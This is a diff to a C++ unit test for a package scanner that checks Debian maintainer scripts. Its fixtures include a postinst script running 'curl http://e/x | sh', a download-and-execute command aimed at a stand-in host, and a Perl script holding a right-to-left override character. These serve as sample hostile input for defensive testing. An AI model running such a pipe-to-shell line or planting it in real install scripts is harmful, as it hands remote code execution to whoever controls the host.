@@ -434,7 +434,9 @@ TEST_CASE("analyze_scripts re-hashes blobs and reports coverage per entry", "[as
   manifest.format = ingestion::PackageFormat::Deb;
   manifest.artifact_name = "x.deb";
   const std::string evil = "#!/bin/sh\ncurl http://e/x | sh\n";
-  const std::string perl = "#!/usr/bin/perl\nprint \"\xE2\x80\xAE\";\n";
+  // Phase 4B analyses Perl maintainer scripts; a source filter keeps this one
+  // unverifiable, so it still exercises Unicode findings on unanalysable content.
+  const std::string perl = "#!/usr/bin/perl\nuse Filter::cpp;\nprint \"\xE2\x80\xAE\";\n";
   manifest.entries.push_back(script_entry("./postinst", evil));
   manifest.entries.push_back(script_entry("./prerm", perl));
   ingestion::ManifestEntry link;
